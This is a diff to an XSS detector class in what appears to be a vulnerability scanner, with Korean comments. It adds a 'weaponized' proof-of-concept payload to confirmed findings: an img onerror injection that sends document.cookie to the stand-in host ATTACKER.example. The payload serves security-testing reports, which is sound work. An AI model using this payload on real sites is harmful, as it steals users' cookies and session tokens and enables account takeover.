@@ -98,6 +98,19 @@ class XSSDetector(Detector):
             return []
 
         excerpt = self._excerpt(src, marker)
+        # 완성형 PoC: XSS 는 curl 이 아니라 '브라우저에서 실행'되는 것이 재현이다.
+        # 실행이 확인된 경우, 무기화(쿠키/토큰 외부 전송) 예시 페이로드를 함께 제시.
+        complete_poc = None
+        if executed == "HIT":
+            weaponized = ("\"'><img src=x onerror=\""
+                          "new Image().src='//ATTACKER.example/c?'+encodeURIComponent(document.cookie)\">")
+            complete_poc = {
+                "type": "xss",
+                "browser_url": where,   # 이 URL 을 브라우저로 열면 주입 스크립트가 실행됨(실측)
+                "weaponized": weaponized,
+                "note": ("브라우저에서 위 URL 을 열면 주입 스크립트가 실행됨(실측: window 마커 HIT). "
+                         "완성형 공격은 아래처럼 쿠키/세션 토큰을 공격자 서버로 전송한다."),
+            }
         return [
             Finding(
                 vuln_type=self.vuln_type,
@@ -112,6 +125,7 @@ class XSSDetector(Detector):
                         "dom_parsed_count": parsed,
                         "script_executed": executed == "HIT",
                         "raw_reflected": reflected_raw,
+                        **({"complete_poc": complete_poc} if complete_poc else {}),
                     },
                 ),
                 repro_steps=[
